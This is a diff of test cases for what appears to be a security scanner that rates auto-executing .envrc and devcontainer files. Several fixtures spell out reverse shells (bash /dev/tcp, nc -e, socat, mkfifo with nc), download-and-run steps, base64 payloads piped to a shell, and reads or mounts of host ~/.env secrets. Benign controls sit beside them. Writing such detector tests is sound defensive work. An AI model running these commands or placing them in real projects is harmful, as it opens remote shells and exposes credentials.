@@ -1025,6 +1025,128 @@ DIFFERENTIAL_CASES = [
         "curl -s -o setup.sh https://example.invalid/setup.sh && ./setup.sh\n",
         "critical",
     ),
+    # --- autoexec14: autoexec13-astra.md 5 false-CRITICAL/crash items & attack controls ---
+    (
+        "a14_envrc_cd_between_dl_and_source_medium",
+        ".envrc",
+        "curl -s -o settings.env https://example.invalid/settings.env\n"
+        "cd local\n"
+        "source settings.env\n",
+        "medium",
+    ),
+    (
+        "a14_envrc_pushd_between_dl_and_run_high",
+        ".envrc",
+        "curl -s -o run.sh https://example.invalid/run.sh\n"
+        "pushd local\n"
+        "bash ./run.sh\n"
+        "popd\n",
+        "high",
+    ),
+    (
+        "a14_envrc_cd_abs_path_dl_run_critical",
+        ".envrc",
+        "curl -s -o /tmp/setup.sh https://example.invalid/setup.sh\n"
+        "cd local\n"
+        "bash /tmp/setup.sh\n",
+        "critical",
+    ),
+    (
+        "a14_envrc_loopback_port_check_medium",
+        ".envrc",
+        "exec 3<>/dev/tcp/127.0.0.1/5432 && true\n",
+        "medium",
+    ),
+    (
+        "a14_envrc_local_mkfifo_medium",
+        ".envrc",
+        "mkfifo .dev-events\n",
+        "medium",
+    ),
+    (
+        "a14_envrc_quoted_mkfifo_help_medium",
+        ".envrc",
+        "printf '%s\\n' 'use mkfifo /tmp/events for local ipc'\n",
+        "medium",
+    ),
+    (
+        "a14_envrc_revshell_dev_tcp_critical",
+        ".envrc",
+        "bash -i >& /dev/tcp/198.51.100.10/4444 0>&1\n",
+        "critical",
+    ),
+    (
+        "a14_envrc_revshell_nc_e_critical",
+        ".envrc",
+        "nc 198.51.100.10 4444 -e /bin/sh\n",
+        "critical",
+    ),
+    (
+        "a14_envrc_revshell_socat_exec_critical",
+        ".envrc",
+        "socat TCP:198.51.100.10:4444 EXEC:/bin/sh\n",
+        "critical",
+    ),
+    (
+        "a14_envrc_revshell_mkfifo_nc_critical",
+        ".envrc",
+        "mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc 198.51.100.10 4444 > /tmp/f\n",
+        "critical",
+    ),
+    (
+        "a14_envrc_decode_json_tool_high",
+        ".envrc",
+        "base64 -d metadata.b64 | python3 -m json.tool\n",
+        "high",
+    ),
+    (
+        "a14_envrc_decode_jq_medium",
+        ".envrc",
+        "base64 -d metadata.b64 | jq .\n",
+        "medium",
+    ),
+    (
+        "a14_envrc_decode_pipe_sh_critical",
+        ".envrc",
+        "base64 -d payload.b64 | sh\n",
+        "critical",
+    ),
+    (
+        "a14_envrc_decode_pipe_python_stdin_critical",
+        ".envrc",
+        "base64 -d payload.b64 | python3 -\n",
+        "critical",
+    ),
+    (
+        "a14_devcontainer_cp_env_example_quiet",
+        ".devcontainer/devcontainer.json",
+        '{"postCreateCommand": "test -f .env || cp .env.example .env"}\n',
+        None,
+    ),
+    (
+        "a14_devcontainer_host_home_env_critical",
+        ".devcontainer/devcontainer.json",
+        '{"postCreateCommand": "cat ~/.env"}\n',
+        "critical",
+    ),
+    (
+        "a14_devcontainer_mount_env_critical",
+        ".devcontainer/devcontainer.json",
+        '{"mounts": ["source=${localEnv:HOME}/.env,target=/env,type=bind"]}\n',
+        "critical",
+    ),
+    (
+        "a14_devcontainer_null_mounts_quiet",
+        ".devcontainer/devcontainer.json",
+        '{"mounts": null}\n',
+        None,
+    ),
+    (
+        "a14_devcontainer_wrong_type_mounts_quiet",
+        ".devcontainer/devcontainer.json",
+        '{"mounts": 123}\n',
+        None,
+    ),
 ]
 
 EXTRA_FILES = {
